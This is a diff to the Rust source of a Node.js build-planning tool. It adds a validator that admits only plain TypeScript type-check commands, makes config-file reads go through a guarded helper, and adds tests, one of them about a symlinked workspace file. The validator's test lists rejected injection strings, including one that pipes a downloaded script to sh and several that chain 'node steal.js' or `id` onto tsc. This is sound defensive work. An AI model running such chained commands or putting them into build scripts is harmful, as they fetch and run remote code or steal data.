@@ -253,7 +253,7 @@ fn start_command(app: &NodeApp, env: &Env) -> Option<String> {
 
 fn vite_out_dir(app: &NodeApp) -> String {
     for f in ["vite.config.ts", "vite.config.js", "vite.config.mjs", "vite.config.mts"] {
-        if let Ok(text) = std::fs::read_to_string(app.dir.join(f))
+        if let Ok(text) = crate::detect::app_text(&app.dir, f)
             && let Some(idx) = text.find("outDir")
         {
             let rest = &text[idx + 6..];
@@ -325,7 +325,7 @@ fn next_config(app: &NodeApp) -> Option<String> {
         "next.config.cjs",
     ]
     .iter()
-    .find_map(|f| std::fs::read_to_string(app.dir.join(f)).ok())
+    .find_map(|f| crate::detect::app_text(&app.dir, f).ok())
     .map(|t| strip_js_comments(&t))
 }
 
@@ -511,7 +511,7 @@ fn nitro_start(start: Option<&str>) -> bool {
 fn tanstack_nitro(app: &NodeApp) -> bool {
     app.has_dep("nitro")
         && ["vite.config.ts", "vite.config.js"].iter().any(|f| {
-            std::fs::read_to_string(app.dir.join(f))
+            crate::detect::app_text(&app.dir, f)
                 .map(|t| t.contains("nitro"))
                 .unwrap_or(false)
         })
@@ -528,7 +528,7 @@ enum Runtime {
 fn read_first(app: &NodeApp, files: &[&str]) -> String {
     files
         .iter()
-        .find_map(|f| std::fs::read_to_string(app.dir.join(f)).ok())
+        .find_map(|f| crate::detect::app_text(&app.dir, f).ok())
         .unwrap_or_default()
 }
 
@@ -567,7 +567,7 @@ fn react_router_spa(app: &NodeApp) -> bool {
 }
 
 fn angular_out(app: &NodeApp, env: &Env) -> Option<String> {
-    let text = std::fs::read_to_string(app.dir.join("angular.json")).ok()?;
+    let text = crate::detect::app_text(&app.dir, "angular.json").ok()?;
     let v: serde_json::Value = serde_json::from_str(&text).ok()?;
     let projects = v.get("projects")?.as_object()?;
     let wanted = env.config("ANGULAR_PROJECT").map(|(p, _)| p);
@@ -597,7 +597,7 @@ fn expo_spa(app: &NodeApp) -> bool {
     if !app.has_dep("expo") || !app.has_dep("react-native-web") {
         return false;
     }
-    let Ok(text) = std::fs::read_to_string(app.dir.join("app.json")) else {
+    let Ok(text) = crate::detect::app_text(&app.dir, "app.json") else {
         return false;
     };
     let Ok(v) = serde_json::from_str::<serde_json::Value>(&text) else {
@@ -726,7 +726,7 @@ fn pnpm_allowed_builds(app: &NodeApp) -> Vec<String> {
         .and_then(|o| o.as_array())
         .map(|a| a.iter().filter_map(|v| v.as_str().map(|s| s.to_string())).collect())
         .unwrap_or_default();
-    if let Ok(text) = std::fs::read_to_string(app.root.join("pnpm-workspace.yaml"))
+    if let Ok(text) = crate::detect::app_text(&app.root, "pnpm-workspace.yaml")
         && let Ok(y) = serde_norway::from_str::<serde_norway::Value>(&text)
     {
         if let Some(m) = y.get("allowBuilds").and_then(|m| m.as_mapping()) {
@@ -751,7 +751,7 @@ fn pnpm_lock_lacks_build_info(app: &NodeApp, lockfile: &str) -> bool {
     if lockfile.is_empty() {
         return false;
     }
-    let text = std::fs::read_to_string(app.root.join(lockfile)).unwrap_or_default();
+    let text = crate::detect::app_text(&app.root, lockfile).unwrap_or_default();
     !text.contains("requiresBuild:")
 }
 
@@ -795,7 +795,7 @@ fn nx_next_app(app: &NodeApp, env: &Env) -> Option<(String, String)> {
     let mut apps = Vec::new();
     for rel in workspace_dirs(app) {
         let dir = app.dir.join(&rel);
-        let pj: Value = std::fs::read(dir.join("package.json"))
+        let pj: Value = crate::detect::app_bytes(&dir, "package.json")
             .ok()
             .and_then(|b| serde_json::from_slice(&b).ok())
             .unwrap_or(Value::Null);
@@ -834,7 +834,7 @@ fn patches_hash(root: &std::path::Path) -> String {
     for (spec, file) in &list {
         buf.extend_from_slice(spec.as_bytes());
         buf.push(0);
-        buf.extend_from_slice(&std::fs::read(root.join(file)).unwrap_or_default());
+        buf.extend_from_slice(&crate::detect::app_bytes(root, file).unwrap_or_default());
         buf.push(0);
     }
     layerpack_store::sha256_bytes(&buf).hex()
@@ -1057,7 +1057,7 @@ fn plan_inner(app: &NodeApp, env: &Env, name: &str) -> Result<Plan> {
         }
         format!("manifests:{}", layerpack_store::sha256_bytes(&manifests).hex())
     } else {
-        layerpack_store::sha256_bytes(&std::fs::read(app.root.join(&lockfile))?).hex()
+        layerpack_store::sha256_bytes(&crate::detect::app_bytes(&app.root, &lockfile)?).hex()
     };
     let rt = runtime(app, env)?;
     let scripts_off = env
@@ -1096,10 +1096,12 @@ fn plan_inner(app: &NodeApp, env: &Env, name: &str) -> Result<Plan> {
     } else {
         Vec::new()
     };
+    let declared =
+        layerpack_npm::scripts::policy_for(manager, &app.root, &app.package_json, script_override.as_deref())?;
     let policy = if script_override.is_none() && !allowed_builds.is_empty() {
         layerpack_npm::scripts::Policy::Only(allowed_builds.clone())
     } else {
-        layerpack_npm::scripts::policy_for(manager, &app.root, &app.package_json, script_override.as_deref())
+        declared
     };
     let unknown_scripts = matches!(manager, "yarn" | "bun") || lockfile.is_empty();
     let guess_scripts = manager == "pnpm" && pnpm_lock_lacks_build_info(app, &lockfile);
@@ -1813,7 +1815,7 @@ fn plan_inner(app: &NodeApp, env: &Env, name: &str) -> Result<Plan> {
 }
 
 fn yarn_berry_version(app: &NodeApp) -> (String, Option<String>) {
-    let rc = std::fs::read_to_string(app.root.join(".yarnrc.yml")).unwrap_or_default();
+    let rc = crate::detect::app_text(&app.root, ".yarnrc.yml").unwrap_or_default();
     for line in rc.lines() {
         if let Some(p) = line.trim().strip_prefix("yarnPath:") {
             let p = p.trim().trim_matches('"').trim_matches('\'').to_string();
@@ -1831,7 +1833,7 @@ fn yarn_berry_version(app: &NodeApp) -> (String, Option<String>) {
     if let Some(v) = &app.pm_version {
         return (v.clone(), None);
     }
-    let lock = std::fs::read_to_string(app.root.join("yarn.lock")).unwrap_or_default();
+    let lock = crate::detect::app_text(&app.root, "yarn.lock").unwrap_or_default();
     let meta: u32 = lock
         .lines()
         .skip_while(|l| !l.starts_with("__metadata:"))
@@ -1903,8 +1905,9 @@ fn plan_yarn_berry(app: &NodeApp, env: &Env, mut b: PlanBuilder) -> Result<Plan>
     yenv.insert("YARN_ENABLE_INLINE_BUILDS".to_string(), "1".to_string());
     let linker = yarn_linker(&app.root);
     if linker == "pnpm" {
-        // Its index is hardlinked into node_modules, and the app cache is another mount inside a step.
-        yenv.insert("YARN_GLOBAL_FOLDER".to_string(), "{work}/yarn".to_string());
+        // Its index is hardlinked into node_modules, and every directory a step writes is its own mount: only a
+        // folder of the source copy is on the same one.
+        yenv.insert("YARN_GLOBAL_FOLDER".to_string(), format!("{{src}}/{YARN_PNPM_INDEX}"));
     }
     let install_deps: Vec<&str> = if yarn_path.is_some() {
         vec!["node", "source"]
@@ -2011,7 +2014,11 @@ fn plan_yarn_berry(app: &NodeApp, env: &Env, mut b: PlanBuilder) -> Result<Plan>
                     dest: "app".into(),
                     from: LayerFrom::WorkDir {
                         path: ".".into(),
-                        exclude: vec![],
+                        exclude: if linker == "pnpm" {
+                            vec![YARN_PNPM_INDEX.into()]
+                        } else {
+                            vec![]
+                        },
                     },
                 },
                 &[&last],
@@ -2193,13 +2200,22 @@ fn native_bundle_eligible(app: &NodeApp, env: &Env, build_cmd: &str, lockfile: &
     for part in build_cmd.split("&&").map(|p| p.trim()) {
         if part == "vite build" {
             saw_vite = true;
-        } else if !saw_vite && (part.starts_with("tsc") || part.starts_with("vue-tsc")) && !part.contains("--outDir") {
+        } else if !saw_vite && typecheck_command(part) {
             checks.push(part.to_string());
         } else {
             return None;
         }
     }
     if saw_vite { Some(checks) } else { None }
+}
+
+const YARN_PNPM_INDEX: &str = ".yarn/layerpack-global";
+
+fn typecheck_command(part: &str) -> bool {
+    let mut words = part.split(' ').filter(|w| !w.is_empty());
+    matches!(words.next(), Some("tsc" | "vue-tsc"))
+        && !part.contains("--outDir")
+        && words.all(|w| w.chars().all(|c| c.is_ascii_alphanumeric() || "-_./=:,@".contains(c)))
 }
 
 fn types_only_check(app: &NodeApp, checks: &[String]) -> bool {
@@ -2213,7 +2229,7 @@ fn types_only_check(app: &NodeApp, checks: &[String]) -> bool {
         let n = e.file_name().to_string_lossy().into_owned();
         n.starts_with("tsconfig")
             && n.ends_with(".json")
-            && std::fs::read_to_string(e.path())
+            && crate::detect::app_text(&app.dir, e.file_name())
                 .map(|t| t.contains("maxNodeModuleJsDepth"))
                 .unwrap_or(true)
     })
@@ -2358,7 +2374,7 @@ fn plan_native_spa(
 
 /// Yarn berry's `nodeLinker`; `pnp` when it is not set.
 fn yarn_linker(root: &std::path::Path) -> String {
-    std::fs::read_to_string(root.join(".yarnrc.yml"))
+    crate::detect::app_text(root, ".yarnrc.yml")
         .unwrap_or_default()
         .lines()
         .find_map(|l| l.trim().strip_prefix("nodeLinker:"))
@@ -2379,7 +2395,7 @@ fn pnpm_spec(app: &NodeApp) -> String {
     {
         return layerpack_semver::fuzzy_version(v);
     }
-    let lock = std::fs::read_to_string(app.root.join("pnpm-lock.yaml")).unwrap_or_default();
+    let lock = crate::detect::app_text(&app.root, "pnpm-lock.yaml").unwrap_or_default();
     let ver = lock
         .lines()
         .find_map(|l| l.strip_prefix("lockfileVersion:"))
@@ -2483,7 +2499,7 @@ fn spa_fallback(app: &NodeApp, env: &Env) -> bool {
         return v != "false";
     }
     if app.dir.join("Staticfile").exists() {
-        let text = std::fs::read_to_string(app.dir.join("Staticfile")).unwrap_or_default();
+        let text = crate::detect::app_text(&app.dir, "Staticfile").unwrap_or_default();
         if let Some(v) = text.lines().find_map(|l| l.trim().strip_prefix("index_fallback:")) {
             return v.trim() == "true";
         }
@@ -2880,6 +2896,37 @@ pub fn spa_caddyfile(root: &str, fallback: bool) -> String {
 mod tests {
     use super::*;
 
+    #[test]
+    fn only_a_type_checker_with_flags_runs_beside_the_bundle() {
+        for ok in [
+            "tsc",
+            "tsc -b",
+            "vue-tsc --noEmit",
+            "tsc -p tsconfig.app.json --noEmit",
+            "tsc  --project ./config/tsconfig.json",
+        ] {
+            assert!(typecheck_command(ok), "{ok}");
+        }
+        for bad in [
+            "tsc; curl https://example.com/x | sh",
+            "tsc || node steal.js",
+            "tsc & node steal.js",
+            "tsc $(node steal.js)",
+            "tsc `id`",
+            "tsc > /dev/null",
+            "tsc\nnode steal.js",
+            "tsc\tnode steal.js",
+            "tscx",
+            "tsc-wrapper",
+            "vue-tsc2 -b",
+            "node tsc",
+            "tsc --outDir dist",
+            "",
+        ] {
+            assert!(!typecheck_command(bad), "{bad:?}");
+        }
+    }
+
     fn next_app(dir: &std::path::Path, start: &str, config: &str) -> NodeApp {
         let pj = serde_json::json!({ "dependencies": { "next": "15.3.0" }, "scripts": { "build": "next build", "start": start } });
         std::fs::write(dir.join("package.json"), pj.to_string()).unwrap();
@@ -2963,6 +3010,38 @@ mod tests {
         );
         assert_eq!(rt("next start", "module.exports = {}"), Some((true, None)));
         std::fs::remove_dir_all(&dir).unwrap();
+    }
+
+    #[test]
+    fn a_pnpm_workspace_file_that_is_refused_stops_the_plan() {
+        let base = crate::detect::scratch_dir("node-pnpm-policy");
+        let dir = base.join("app");
+        std::fs::create_dir_all(&dir).unwrap();
+        let manifest = r#"{"name":"app","packageManager":"pnpm@9.15.0","scripts":{"start":"node index.js"}}"#;
+        std::fs::write(dir.join("package.json"), manifest).unwrap();
+        std::fs::write(dir.join("index.js"), "console.log(1)\n").unwrap();
+        std::fs::write(
+            dir.join("pnpm-lock.yaml"),
+            "lockfileVersion: '9.0'\n\nimporters:\n\n  .: {}\n",
+        )
+        .unwrap();
+        crate::plan_app(&dir, &Env::default()).unwrap();
+        std::fs::write(base.join("outside.yaml"), "onlyBuiltDependencies: [esbuild]\n").unwrap();
+        std::os::unix::fs::symlink("../outside.yaml", dir.join("pnpm-workspace.yaml")).unwrap();
+        let err = crate::plan_app(&dir, &Env::default()).unwrap_err();
+        assert!(
+            format!("{err:#}").contains("pnpm-workspace.yaml cannot be read"),
+            "{err:#}"
+        );
+        assert_eq!(
+            crate::errors::classify(&err),
+            crate::errors::ErrorClass::Config,
+            "{err:#}"
+        );
+        let mut chosen = Env::default();
+        chosen.vars.insert("LAYERPACK_INSTALL_SCRIPTS".into(), "none".into());
+        crate::plan_app(&dir, &chosen).unwrap();
+        std::fs::remove_dir_all(&base).unwrap();
     }
 
     #[test]
